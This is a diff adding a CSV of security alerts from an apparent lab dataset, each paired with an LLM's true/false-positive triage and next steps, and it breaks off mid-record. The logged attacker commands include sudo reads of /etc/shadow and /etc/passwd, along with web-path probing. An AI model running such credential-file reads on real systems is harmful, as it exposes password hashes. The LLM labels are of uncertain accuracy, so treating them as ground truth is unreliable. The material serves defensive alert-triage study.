@@ -1,0 +1,787 @@
+item_id,text
+ait:wilson:1690059401.310724995,"rule.level: 4
+rule.description: First time user executed sudo.
+rule.groups: syslog, sudo
+rule.mitre.tactic: Privilege Escalation, Defense Evasion
+rule.mitre.technique: Sudo and Sudo Caching
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: sudo
+decoder.name: sudo
+location: /var/log/auth.log
+data.srcuser: user-1b503117
+data.dstuser: user-c31c7079
+data.command: list
+full_log: Feb  7 11:48:32 intranet-server sudo: jwilkinson : TTY=pts/1 ; PWD=/var/www/intranet.hallbrown.wilson.com/wp-content/uploads/2022/02 ; USER=root ; COMMAND=list
+
+--- LLM ---
+TP? True | priority high | conf 0.85
+RATIONALE: The alert indicates a user executed 'sudo' to switch to root, which is a privilege escalation attempt. The command 'list' executed as root could be part of reconnaissance or exploitation.
+EVIDENCE: ['rule.description', 'rule.mitre.tactic', 'rule.mitre.technique', 'data.srcuser', 'data.dstuser', 'data.command', 'full_log']
+NEXT STEPS: [""Verify if the user 'user-1b503117' has legitimate sudo access."", ""Check the command history for 'user-1b503117' to determine if the 'list' command was part of a larger attack."", ""Investigate the directory '/var/www/intranet.hallbrown.wilson.com/wp-content/uploads/2022/02' for suspicious files or activity.""]"
+ait:wilson:1690059387.310719057,"rule.level: 3
+rule.description: User successfully changed UID.
+rule.groups: syslog, su, authentication_success
+rule.mitre.tactic: Defense Evasion, Persistence, Privilege Escalation, Initial Access
+rule.mitre.technique: Valid Accounts
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: su
+decoder.name: su
+location: /var/log/auth.log
+data.srcuser: user-6eaebeda
+data.dstuser: user-aaee2a58
+full_log: Feb  7 11:48:18 intranet-server su[6084]: + /dev/pts/1 www-data:jwilkinson
+
+--- LLM ---
+TP? True | priority critical | conf 0.9500000000000001
+RATIONALE: The alert indicates a user successfully changed UID, which is a sign of privilege escalation or persistence. The 'User successfully changed UID' rule and the presence of a UID change in the log strongly suggest malicious activity.
+EVIDENCE: ['rule.description', 'rule.mitre.tactic', 'rule.mitre.technique', 'data.srcuser', 'data.dstuser', 'full_log']
+NEXT STEPS: [""Investigate the user account 'user-aaee2a58' for unauthorized access or privilege escalation."", 'Check system logs for any other suspicious UID changes or authentication events.', ""Verify if the user 'www-data:jwilkinson' has legitimate access to perform such actions.""]"
+ait:santos:1687477683.16223775,"rule.level: 3
+rule.description: User successfully changed UID.
+rule.groups: syslog, su, authentication_success
+rule.mitre.tactic: Defense Evasion, Persistence, Privilege Escalation, Initial Access
+rule.mitre.technique: Valid Accounts
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: su
+decoder.name: su
+location: /var/log/auth.log
+data.srcuser: user-6eaebeda
+data.dstuser: user-29fe794b
+full_log: Jan 17 11:58:17 intranet-server su[20749]: + /dev/pts/1 www-data:gmorgan
+
+--- LLM ---
+TP? True | priority critical | conf 0.9500000000000001
+RATIONALE: The alert indicates a user successfully changed UID, which is a sign of privilege escalation or persistence. The 'User successfully changed UID' rule and the presence of a UID change in the log strongly suggest malicious activity.
+EVIDENCE: ['rule.description', 'rule.mitre.tactic', 'rule.mitre.technique', 'data.srcuser', 'data.dstuser', 'full_log']
+NEXT STEPS: [""Verify if the user 'user-6eaebeda' has legitimate access to change the UID of 'user-29fe794b'."", 'Check for other suspicious UID changes or unauthorized access attempts on the host.', 'Investigate the system logs for any other signs of privilege escalation or persistence.']"
+ait:wardbeck:1688763959.10678179,"rule.level: 3
+rule.description: Successful sudo to ROOT executed.
+rule.groups: syslog, sudo
+rule.mitre.tactic: Privilege Escalation, Defense Evasion
+rule.mitre.technique: Sudo and Sudo Caching
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: sudo
+decoder.name: sudo
+location: /var/log/auth.log
+data.srcuser: user-8bdd80bf
+data.dstuser: user-c31c7079
+data.command: /bin/cat /etc/shadow
+full_log: Jan 23 12:55:15 intranet-server sudo:    blord : TTY=pts/1 ; PWD=/var/www/intranet.hurstwong.wardbeck.info/wp-content/uploads/2022/01 ; USER=root ; COMMAND=/bin/cat /etc/shadow
+
+--- LLM ---
+TP? True | priority critical | conf 0.9500000000000001
+RATIONALE: Successful sudo to root executed indicates privilege escalation, which is a clear sign of attacker activity. The command '/bin/cat /etc/shadow' suggests the attacker is attempting to access sensitive user credentials.
+EVIDENCE: ['rule.description', 'data.srcuser', 'data.dstuser', 'data.command', 'full_log']
+NEXT STEPS: [""Verify if the user 'user-8bdd80bf' has legitimate access to sudo and /etc/shadow."", 'Check for additional sudo logs or other suspicious commands executed by this user.', 'Investigate the origin of the sudo command and whether it was initiated from a compromised system.']"
+ait:wardbeck:1688763945.10674854,"rule.level: 3
+rule.description: User successfully changed UID.
+rule.groups: syslog, su, authentication_success
+rule.mitre.tactic: Defense Evasion, Persistence, Privilege Escalation, Initial Access
+rule.mitre.technique: Valid Accounts
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: su
+decoder.name: su
+location: /var/log/auth.log
+data.srcuser: user-6eaebeda
+data.dstuser: user-7501a338
+full_log: Jan 23 12:55:01 intranet-server su[28708]: + /dev/pts/1 www-data:blord
+
+--- LLM ---
+TP? True | priority critical | conf 0.9500000000000001
+RATIONALE: The alert indicates a user successfully changed UID, which is a clear sign of privilege escalation or persistence. The 'User successfully changed UID' rule and the presence of a non-privileged user (www-data) attempting to switch to another user (blord) suggest malicious intent.
+EVIDENCE: ['rule.description', 'rule.mitre.tactic', 'rule.mitre.technique', 'data.srcuser', 'data.dstuser', 'full_log']
+NEXT STEPS: [""Investigate the user 'blord' for any suspicious activity or unauthorized access."", 'Check system logs for additional authentication or privilege escalation attempts.', ""Verify if the user 'www-data' has been compromised or is being used as a pivot point.""]"
+ait:santos:1687477693.16225164,"rule.level: 4
+rule.description: First time user executed sudo.
+rule.groups: syslog, sudo
+rule.mitre.tactic: Privilege Escalation, Defense Evasion
+rule.mitre.technique: Sudo and Sudo Caching
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: sudo
+decoder.name: sudo
+location: /var/log/auth.log
+data.srcuser: user-8bdea3ed
+data.dstuser: user-c31c7079
+data.command: list
+full_log: Jan 17 11:58:27 intranet-server sudo:  gmorgan : TTY=pts/1 ; PWD=/var/www/intranet.smith.santos.com/wp-content/uploads/2022/01 ; USER=root ; COMMAND=list
+
+--- LLM ---
+TP? True | priority high | conf 0.85
+RATIONALE: The alert indicates a user executed 'sudo' for the first time, which is a sign of potential privilege escalation. The command 'list' executed as root could be part of reconnaissance or preparation for further malicious actions.
+EVIDENCE: ['rule.description', 'rule.mitre.tactic', 'rule.mitre.technique', 'data.srcuser', 'data.dstuser', 'data.command', 'full_log']
+NEXT STEPS: [""Investigate the user 'user-8bdea3ed' and their access privileges."", 'Check the command history and logs for any suspicious activity around the sudo execution.', 'Verify if the user has legitimate need for sudo access and if the command was part of normal operations.']"
+ait:santos:1687477683.16224222,"rule.level: 3
+rule.description: PAM: Login session opened.
+rule.groups: pam, syslog, authentication_success
+rule.mitre.tactic: Defense Evasion, Persistence, Privilege Escalation, Initial Access
+rule.mitre.technique: Valid Accounts
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: su
+decoder.name: pam
+location: /var/log/auth.log
+data.dstuser: user-8bdea3ed
+full_log: Jan 17 11:58:17 intranet-server su[20749]: pam_unix(su:session): session opened for user gmorgan by (uid=33)
+
+--- LLM ---
+TP? True | priority medium | conf 0.85
+RATIONALE: The 'PAM: Login session opened' alert indicates a successful login, which could be part of privilege escalation or persistence. The user 'gmorgan' is likely being used for unauthorized access.
+EVIDENCE: ['rule.mitre.tactic', 'rule.mitre.technique', 'data.dstuser', 'full_log']
+NEXT STEPS: [""Verify if the user 'gmorgan' has legitimate access to the system."", 'Check for any recent changes in user permissions or access logs.', 'Investigate if this login is part of a larger privilege escalation attempt.']"
+ait:wilson:1690059407.310725453,"rule.level: 3
+rule.description: Successful sudo to ROOT executed.
+rule.groups: syslog, sudo
+rule.mitre.tactic: Privilege Escalation, Defense Evasion
+rule.mitre.technique: Sudo and Sudo Caching
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: sudo
+decoder.name: sudo
+location: /var/log/auth.log
+data.srcuser: user-1b503117
+data.dstuser: user-c31c7079
+data.command: /bin/cat /etc/passwd
+full_log: Feb  7 11:48:39 intranet-server sudo: jwilkinson : TTY=pts/1 ; PWD=/var/www/intranet.hallbrown.wilson.com/wp-content/uploads/2022/02 ; USER=root ; COMMAND=/bin/cat /etc/passwd
+
+--- LLM ---
+TP? True | priority critical | conf 0.9500000000000001
+RATIONALE: Successful sudo to root indicates privilege escalation, which is a clear sign of attacker activity. The command '/bin/cat /etc/passwd' suggests the attacker is gathering system information.
+EVIDENCE: ['rule.description', 'data.srcuser', 'data.dstuser', 'data.command', 'full_log']
+NEXT STEPS: [""Verify if the user 'user-1b503117' has legitimate sudo access to root."", 'Check the system logs for any other suspicious sudo commands or unauthorized access attempts.', 'Investigate the origin of the command and determine if it was initiated by an authorized user or an attacker.']"
+ait:santos:1687477695.16226722,"rule.level: 3
+rule.description: PAM: Login session closed.
+rule.groups: pam, syslog
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: sudo
+decoder.name: pam
+location: /var/log/auth.log
+data.dstuser: user-c31c7079
+full_log: Jan 17 11:58:29 intranet-server sudo: pam_unix(sudo:session): session closed for user root
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The 'PAM: Login session closed.' alert indicates a normal system event, not malicious activity.
+EVIDENCE: ['rule.description', 'full_log']
+NEXT STEPS: ['Verify if the user account was recently compromised.', 'Check for other related login/logout events.', 'Review system logs for unusual activity around the same time.']"
+ait:wardbeck:1688763957.10677718,"rule.level: 4
+rule.description: First time user executed sudo.
+rule.groups: syslog, sudo
+rule.mitre.tactic: Privilege Escalation, Defense Evasion
+rule.mitre.technique: Sudo and Sudo Caching
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: sudo
+decoder.name: sudo
+location: /var/log/auth.log
+data.srcuser: user-8bdd80bf
+data.dstuser: user-c31c7079
+data.command: list
+full_log: Jan 23 12:55:14 intranet-server sudo:    blord : TTY=pts/1 ; PWD=/var/www/intranet.hurstwong.wardbeck.info/wp-content/uploads/2022/01 ; USER=root ; COMMAND=list
+
+--- LLM ---
+TP? True | priority high | conf 0.85
+RATIONALE: The alert indicates a user executed 'sudo' to switch to root, which is a privilege escalation attempt. The command 'list' executed as root could be part of reconnaissance or data exfiltration.
+EVIDENCE: ['rule.description', 'rule.mitre.tactic', 'rule.mitre.technique', 'data.srcuser', 'data.dstuser', 'data.command', 'full_log']
+NEXT STEPS: [""Investigate the user 'user-8bdd80bf' and their access privileges."", 'Check the command history and logs for any suspicious activity under the root user.', ""Verify if the 'list' command was used to access sensitive files or directories.""]"
+ait:santos:1687477695.16225611,"rule.level: 3
+rule.description: Successful sudo to ROOT executed.
+rule.groups: syslog, sudo
+rule.mitre.tactic: Privilege Escalation, Defense Evasion
+rule.mitre.technique: Sudo and Sudo Caching
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: sudo
+decoder.name: sudo
+location: /var/log/auth.log
+data.srcuser: user-8bdea3ed
+data.dstuser: user-c31c7079
+data.command: /bin/cat /etc/shadow
+full_log: Jan 17 11:58:29 intranet-server sudo:  gmorgan : TTY=pts/1 ; PWD=/var/www/intranet.smith.santos.com/wp-content/uploads/2022/01 ; USER=root ; COMMAND=/bin/cat /etc/shadow
+
+--- LLM ---
+TP? True | priority critical | conf 0.9500000000000001
+RATIONALE: The alert indicates a successful sudo to root, with the command '/bin/cat /etc/shadow' suggesting an attempt to access sensitive system files, which is a clear sign of privilege escalation.
+EVIDENCE: ['rule.description', 'data.srcuser', 'data.dstuser', 'data.command', 'full_log']
+NEXT STEPS: [""Verify if the user 'user-8bdea3ed' has legitimate access to perform sudo commands."", 'Check the system logs for additional sudo activity or other suspicious commands executed by this user.', 'Investigate the source of the command execution and determine if it was initiated by an attacker or a misconfigured script.']"
+ait:wardbeck:1688763945.10675297,"rule.level: 3
+rule.description: PAM: Login session opened.
+rule.groups: pam, syslog, authentication_success
+rule.mitre.tactic: Defense Evasion, Persistence, Privilege Escalation, Initial Access
+rule.mitre.technique: Valid Accounts
+agent.name: host-f426adde
+predecoder.hostname: host-f255c46b
+predecoder.program_name: su
+decoder.name: pam
+location: /var/log/auth.log
+data.dstuser: user-8bdd80bf
+full_log: Jan 23 12:55:01 intranet-server su[28708]: pam_unix(su:session): session opened for user blord by (uid=33)
+
+--- LLM ---
+TP? True | priority critical | conf 0.85
+RATIONALE: The alert indicates a successful session opened for a user, which could be an attacker impersonating a legitimate user to gain persistence or escalate privileges.
+EVIDENCE: ['rule.mitre.tactic', 'rule.mitre.technique', 'data.dstuser', 'full_log']
+NEXT STEPS: [""Verify if the user 'blord' is a legitimate system account or an attacker impersonating a user."", 'Check for any recent suspicious activity or unauthorized access attempts associated with this user.', 'Review system logs for any other signs of privilege escalation or persistence mechanisms.']"
+ait:wilson:1690057362.230287709,"rule.level: 5
+rule.description: Apache: Attempt to access forbidden file or directory.
+rule.groups: apache, web, access_denied
+agent.name: host-f426adde
+decoder.name: apache-errorlog
+location: /var/log/apache2/intranet-error.log
+data.srcip: ip-priv-b4ccdce2
+data.srcport: 56686
+data.id: AH01630
+full_log: [Mon Feb 07 11:14:33.526921 2022] [authz_core:error] [pid 5340] [client ip-priv-b4ccdce2:56686] AH01630: client denied by server configuration: /var/www/intranet.hallbrown.wilson.com/wp-includes/css/dist/widgets/.hta
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The alert indicates an access denied event due to server configuration, which is typically a misconfiguration or benign attempt to access a restricted file.
+EVIDENCE: ['rule.description', 'rule.groups', 'data.srcip', 'full_log']
+NEXT STEPS: ['Verify if the file path /var/www/intranet.hallbrown.wilson.com/wp-includes/css/dist/widgets/.hta is intentionally restricted.', 'Check if the IP address ip-priv-b4ccdce2 is a known internal or external source of suspicious activity.', 'Review Apache configuration to ensure that access restrictions are properly set and not blocking legitimate traffic.']"
+ait:wilson:1690056444.20865348,"rule.level: 6
+rule.description: sshd: insecure connection attempt (scan).
+rule.groups: syslog, sshd, recon
+rule.mitre.tactic: Lateral Movement
+rule.mitre.technique: SSH
+agent.name: host-f426adde
+predecoder.hostname: host-f1377cc9
+predecoder.program_name: sshd
+decoder.name: sshd
+location: /var/log/auth.log
+data.srcip: ip-priv-65e0e0fe
+data.srcport: 51538
+full_log: Feb  7 10:59:15 inet-firewall sshd[6325]: Did not receive identification string from ip-priv-65e0e0fe port 51538
+
+--- LLM ---
+TP? True | priority high | conf 0.85
+RATIONALE: The alert 'sshd: insecure connection attempt (scan)' indicates a potential SSH scan, which is a reconnaissance activity. The lack of identification string suggests an attempt to probe or scan the SSH service.
+EVIDENCE: ['rule.description', 'rule.mitre.tactic', 'rule.mitre.technique', 'data.srcip', 'data.srcport', 'full_log']
+NEXT STEPS: [""Verify if the IP address 'ip-priv-65e0e0fe' is a known internal or external scanning source."", 'Check for additional SSH connection attempts from the same IP or related IPs in the logs.', 'Review firewall rules to block or limit SSH access from suspicious sources.']"
+ait:wilson:1690057170.185254281,"rule.level: 5
+rule.description: Web server 400 error code.
+rule.groups: web, accesslog, attack
+agent.name: host-f426adde
+decoder.name: web-accesslog
+location: /var/log/apache2/intranet-access.log
+data.srcip: ip-priv-b4ccdce2
+data.url: /wp-includes/blocks/spacer/mytag_js
+data.id: 404
+full_log: ip-priv-b4ccdce2 - - [07/Feb/2022:11:11:21 +0000] ""GET /wp-includes/blocks/spacer/mytag_js HTTP/1.1"" 404 363 ""-"" ""Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)""
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The 'Web server 400 error code' alert reflects a benign 404 error, likely due to a malformed request or non-existent resource.
+EVIDENCE: ['data.id', 'data.url', 'data.srcip', 'full_log']
+NEXT STEPS: ['Verify if the request originated from a known malicious IP or user agent.', 'Check if the URL path is part of a known WordPress plugin or theme directory.', 'Review server logs for similar 404 errors to identify potential scanning or probing activity.']"
+ait:wilson:1690056445.20867136,"rule.level: 6
+rule.description: sshd: insecure connection attempt (scan).
+rule.groups: syslog, sshd, recon
+rule.mitre.tactic: Lateral Movement
+rule.mitre.technique: SSH
+agent.name: host-f426adde
+predecoder.hostname: host-b59e8aee
+predecoder.program_name: sshd
+decoder.name: sshd
+location: /var/log/auth.log
+data.srcip: ip-priv-65e0e0fe
+data.srcport: 56626
+full_log: Feb  7 10:59:15 wilsonahmed-mail sshd[27103]: Did not receive identification string from ip-priv-65e0e0fe port 56626
+
+--- LLM ---
+TP? True | priority high | conf 0.85
+RATIONALE: The alert 'sshd: insecure connection attempt (scan)' indicates a potential SSH scan, which is a reconnaissance activity. The lack of identification string suggests an attempt to probe or scan the SSH service.
+EVIDENCE: ['rule.description', 'rule.mitre.tactic', 'rule.mitre.technique', 'full_log']
+NEXT STEPS: ['Verify if the IP address ip-priv-65e0e0fe is known to be a scanning source.', 'Check SSH logs for additional failed login attempts or suspicious activity from this IP.', 'Consider blocking or rate-limiting traffic from this IP if it is identified as malicious.']"
+ait:wilson:1690057422.244553488,"rule.level: 6
+rule.description: Common web attack.
+rule.groups: web, accesslog, attack
+rule.mitre.tactic: Defense Evasion, Privilege Escalation, Discovery, Initial Access
+rule.mitre.technique: Process Injection, File and Directory Discovery, Exploit Public-Facing Application
+agent.name: host-f426adde
+decoder.name: web-accesslog
+location: /var/log/apache2/intranet-access.log
+data.srcip: ip-priv-b4ccdce2
+data.url: /wp-includes/js/tinymce/plugins/msadc
+data.id: 404
+full_log: ip-priv-b4ccdce2 - - [07/Feb/2022:11:15:34 +0000] ""GET /wp-includes/js/tinymce/plugins/msadc HTTP/1.1"" 404 363 ""-"" ""Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)""
+
+--- LLM ---
+TP? True | priority medium | conf 0.85
+RATIONALE: The request for '/wp-includes/js/tinymce/plugins/msadc' suggests file and directory discovery, which is commonly used in web attacks to identify vulnerabilities.
+EVIDENCE: ['data.url', 'data.id', 'full_log']
+NEXT STEPS: [""Check if the requested path exists on the server to confirm if it's a false positive or a real vulnerability."", ""Investigate the source IP 'ip-priv-b4ccdce2' for any other suspicious activity."", 'Review the web application for potential misconfigurations or exposed files.']"
+ait:wilson:1690057622.293933157,"rule.level: 5
+rule.description: Apache: Attempt to access forbidden file or directory.
+rule.groups: apache, web, access_denied
+agent.name: host-f426adde
+decoder.name: apache-errorlog
+location: /var/log/apache2/intranet-error.log
+data.srcip: ip-priv-b4ccdce2
+data.srcport: 58516
+data.id: AH01630
+full_log: [Mon Feb 07 11:18:53.128992 2022] [authz_core:error] [pid 5867] [client ip-priv-b4ccdce2:58516] AH01630: client denied by server configuration: /var/www/intranet.hallbrown.wilson.com/wp-content/themes/go/dist/images/admin/.hta
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The alert indicates an access denied event due to server configuration, which is typically a misconfiguration or benign attempt to access a restricted file. There is no evidence of malicious intent.
+EVIDENCE: ['rule.description', 'rule.groups', 'data.srcip', 'full_log']
+NEXT STEPS: ['Verify if the file path /var/www/intranet.hallbrown.wilson.com/wp-content/themes/go/dist/images/admin/.hta is intentionally restricted.', 'Check if the request originated from a known internal or external source.', 'Review Apache configuration to ensure that access restrictions are properly set and not blocking legitimate traffic.']"
+ait:wilson:1690057650.300888863,"rule.level: 5
+rule.description: Web server 400 error code.
+rule.groups: web, accesslog, attack
+agent.name: host-f426adde
+decoder.name: web-accesslog
+location: /var/log/apache2/intranet-access.log
+data.srcip: ip-priv-b4ccdce2
+data.url: /wp-content/themes/go/dist/js/admin/cats
+data.id: 404
+full_log: ip-priv-b4ccdce2 - - [07/Feb/2022:11:19:21 +0000] ""GET /wp-content/themes/go/dist/js/admin/cats HTTP/1.1"" 404 363 ""-"" ""Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)""
+
+--- LLM ---
+TP? False | priority low | conf 0.9
+RATIONALE: A 404 error code indicates a missing resource, which is typically benign and not indicative of malicious activity.
+EVIDENCE: ['data.id', 'data.url', 'data.srcip', 'full_log']
+NEXT STEPS: ['Verify if the 404 error is due to a legitimate missing file or a potential path traversal attempt.', 'Check for additional logs or patterns from the same source IP.', 'Ensure web server configurations are secure and prevent directory listing.']"
+ait:wilson:1690056472.21070743,"rule.level: 6
+rule.description: Common web attack.
+rule.groups: web, accesslog, attack
+rule.mitre.tactic: Defense Evasion, Privilege Escalation, Discovery, Initial Access
+rule.mitre.technique: Process Injection, File and Directory Discovery, Exploit Public-Facing Application
+agent.name: host-f426adde
+decoder.name: web-accesslog
+location: /var/log/apache2/intranet-access.log
+data.srcip: ip-priv-b4ccdce2
+data.url: /_mem_bin
+data.id: 404
+full_log: ip-priv-b4ccdce2 - - [07/Feb/2022:10:59:44 +0000] ""GET /_mem_bin HTTP/1.1"" 404 363 ""-"" ""Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)""
+
+--- LLM ---
+TP? True | priority medium | conf 0.85
+RATIONALE: The access to '/_mem_bin' suggests file and directory discovery, which is a common web attack technique. The 404 response indicates the file may not exist, but the request itself is suspicious.
+EVIDENCE: ['data.url', 'data.id', 'full_log']
+NEXT STEPS: [""Check if '/_mem_bin' is a legitimate file or if it was created by an attacker."", ""Investigate the source IP 'ip-priv-b4ccdce2' for any other suspicious activity."", 'Review web server logs for additional requests that may indicate further exploitation attempts.']"
+ait:santos:1687230468.8474175,"rule.level: 11
+rule.description: Multiple IDS alerts for same id (ignoring now this id).
+rule.groups: ids
+agent.name: host-f426adde
+decoder.name: snort
+location: /var/log/suricata/fast.log
+data.srcip: ip-priv-912288bd
+data.dstip: ip-a3d6c4d4
+data.id: 1:2027863:4
+full_log: 01/14/2022-15:18:02.667156  [**] [1:2027863:4] ET INFO Observed DNS Query to .biz TLD [**] [Classification: Potentially Bad Traffic] [Priority: 2] {UDP} ip-priv-912288bd:60453 -> ip-priv-00dec58d:53
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The alert 'Multiple IDS alerts for same id (ignoring now this id)' indicates a benign or routine DNS query with no malicious intent detected.
+EVIDENCE: ['rule.description', 'rule.groups', 'data.srcip', 'data.dstip', 'data.id', 'full_log']
+NEXT STEPS: ['Verify if the DNS query to .biz TLD is part of normal network operations.', 'Check for any related alerts or patterns that may indicate a larger attack vector.', 'Ensure that the IDS rule is not generating false positives for legitimate DNS traffic.']"
+ait:santos:1687291095.37406079,"rule.level: 11
+rule.description: Multiple IDS alerts for same id (ignoring now this id).
+rule.groups: ids
+agent.name: host-f426adde
+decoder.name: snort
+location: /var/log/suricata/fast.log
+data.srcip: ip-priv-912288bd
+data.dstip: ip-a3d6c4d4
+data.id: 1:2027863:4
+full_log: 01/15/2022-08:08:28.267745  [**] [1:2027863:4] ET INFO Observed DNS Query to .biz TLD [**] [Classification: Potentially Bad Traffic] [Priority: 2] {UDP} ip-priv-912288bd:57473 -> ip-priv-00dec58d:53
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The alert 'Multiple IDS alerts for same id (ignoring now this id)' indicates a benign or routine network activity with no malicious intent detected.
+EVIDENCE: ['rule.description', 'rule.groups', 'data.srcip', 'data.dstip', 'data.id', 'full_log']
+NEXT STEPS: ['Verify if the DNS query to .biz TLD is part of normal network operations.', 'Check if the source IP has any known malicious activity or reputation.', 'Review the classification and priority to determine if further investigation is needed.']"
+ait:santos:1687313133.5030326,"rule.level: 11
+rule.description: Multiple IDS alerts for same id (ignoring now this id).
+rule.groups: ids
+agent.name: host-f426adde
+decoder.name: snort
+location: /var/log/suricata/fast.log
+data.srcip: ip-priv-912288bd
+data.dstip: ip-a3d6c4d4
+data.id: 1:2027863:4
+full_log: 01/15/2022-14:15:47.468068  [**] [1:2027863:4] ET INFO Observed DNS Query to .biz TLD [**] [Classification: Potentially Bad Traffic] [Priority: 2] {UDP} ip-priv-912288bd:58050 -> ip-priv-00dec58d:53
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The alert 'Multiple IDS alerts for same id (ignoring now this id)' indicates a benign or routine network activity, likely a DNS query to a known TLD, with no signs of malicious intent.
+EVIDENCE: ['rule.description', 'data.srcip', 'data.dstip', 'data.id', 'full_log']
+NEXT STEPS: ['Verify if the DNS query to .biz TLD is part of normal network operations.', 'Check for any associated DNS resolution attempts or related alerts.', 'Review the source IP for any other suspicious activity in the logs.']"
+ait:santos:1687494715.7897698,"rule.level: 11
+rule.description: Multiple IDS alerts for same id (ignoring now this id).
+rule.groups: ids
+agent.name: host-f426adde
+decoder.name: snort
+location: /var/log/suricata/fast.log
+data.srcip: ip-pub-d9ab2f1a
+data.dstip: ip-122e0b68
+data.id: 1:2230003:1
+full_log: 01/17/2022-16:42:07.947282  [**] [1:2230003:1] SURICATA TLS invalid handshake message [**] [Classification: Generic Protocol Command Decode] [Priority: 3] {TCP} ip-pub-d9ab2f1a:443 -> ip-priv-09941581:46366
+
+--- LLM ---
+TP? False | priority low | conf 0.9
+RATIONALE: The alert indicates a benign TLS handshake issue, likely a false positive with no malicious intent detected.
+EVIDENCE: ['rule.description', 'rule.level', 'data.srcip', 'data.dstip', 'data.id', 'full_log']
+NEXT STEPS: ['Verify if the TLS handshake issue is related to a legitimate service or misconfiguration.', 'Check for additional alerts from the same source or destination.', 'Review the TLS handshake logs for any signs of exploitation or unusual behavior.']"
+ait:wardbeck:1688400156.1231803,"rule.level: 11
+rule.description: Multiple IDS alerts for same id (ignoring now this id).
+rule.groups: ids
+agent.name: host-f426adde
+decoder.name: snort
+location: /var/log/suricata/fast.log
+data.srcip: ip-priv-46fa1253
+data.dstip: ip-e4e22e38
+data.id: 1:2230003:1
+full_log: 01/19/2022-07:51:51.472720  [**] [1:2230003:1] SURICATA TLS invalid handshake message [**] [Classification: Generic Protocol Command Decode] [Priority: 3] {TCP} ip-priv-46fa1253:41568 -> ip-pub-eb4c8353:443
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The alert 'Multiple IDS alerts for same id (ignoring now this id)' indicates a benign or routine network event with no malicious intent detected.
+EVIDENCE: ['rule.description', 'rule.groups', 'data.srcip', 'data.dstip', 'data.id', 'full_log']
+NEXT STEPS: ['Verify if the TLS handshake issue is related to a legitimate service or misconfiguration.', 'Check if the destination IP (ip-pub-eb4c8353) is a known legitimate server.', 'Monitor for any follow-up alerts or anomalies from the same source IP (ip-priv-46fa1253).']"
+ait:wilson:1689716127.18548397,"rule.level: 11
+rule.description: Multiple IDS alerts for same id (ignoring now this id).
+rule.groups: ids
+agent.name: host-f426adde
+decoder.name: snort
+location: /var/log/suricata/fast.log
+data.srcip: ip-priv-d0df55cc
+data.dstip: ip-cf51c140
+data.id: 1:2230010:1
+full_log: 02/03/2022-12:27:17.850795  [**] [1:2230010:1] SURICATA TLS invalid record/traffic [**] [Classification: Generic Protocol Command Decode] [Priority: 3] {TCP} ip-priv-d0df55cc:59744 -> ip-pub-5b6f0c46:443
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The alert 'Multiple IDS alerts for same id (ignoring now this id)' indicates a benign or routine network event with no malicious intent detected.
+EVIDENCE: ['rule.description', 'rule.groups', 'data.srcip', 'data.dstip', 'data.id', 'full_log']
+NEXT STEPS: ['Verify if the TLS alert is part of a known benign protocol behavior.', 'Check if the source IP has a history of generating false positives.', 'Review the full log for any additional context or patterns.']"
+ait:wilson:1689802448.28567121,"rule.level: 11
+rule.description: Multiple IDS alerts for same id (ignoring now this id).
+rule.groups: ids
+agent.name: host-f426adde
+decoder.name: snort
+location: /var/log/suricata/fast.log
+data.srcip: ip-priv-efa18674
+data.dstip: ip-2fe5ac66
+data.id: 1:2230003:1
+full_log: 02/04/2022-12:25:59.935600  [**] [1:2230003:1] SURICATA TLS invalid handshake message [**] [Classification: Generic Protocol Command Decode] [Priority: 3] {TCP} ip-priv-efa18674:44060 -> ip-priv-57cf9f0b:443
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The alert 'Multiple IDS alerts for same id (ignoring now this id)' indicates a benign or routine network event with no malicious intent detected. The rule classification as 'Generic Protocol Command Decode' and the lack of suspicious behavior in the full log support this conclusion.
+EVIDENCE: ['rule.description', 'rule.groups', 'data.srcip', 'data.dstip', 'data.id', 'full_log']
+NEXT STEPS: ['Verify if the TLS handshake issue is related to a legitimate service or misconfiguration.', 'Check if the source IP has a history of benign traffic or known false positives.', 'Review the TLS handshake logs for any patterns or anomalies that may require deeper inspection.']"
+ait:santos:1687184318.3545580,"rule.level: 10
+rule.description: Multiple IDS alerts for same id.
+rule.groups: ids
+agent.name: host-f426adde
+decoder.name: snort
+location: /var/log/suricata/fast.log
+data.srcip: ip-priv-912288bd
+data.dstip: ip-a3d6c4d4
+data.id: 1:2027863:4
+full_log: 01/14/2022-02:28:51.204004  [**] [1:2027863:4] ET INFO Observed DNS Query to .biz TLD [**] [Classification: Potentially Bad Traffic] [Priority: 2] {UDP} ip-priv-912288bd:53189 -> ip-priv-00dec58d:53
+
+--- LLM ---
+TP? False | priority low | conf 0.9
+RATIONALE: The alert 'Multiple IDS alerts for same id.' indicates a benign DNS query to a TLD, which is likely a false positive. The classification as 'Potentially Bad Traffic' does not confirm malicious intent, and the query appears to be routine.
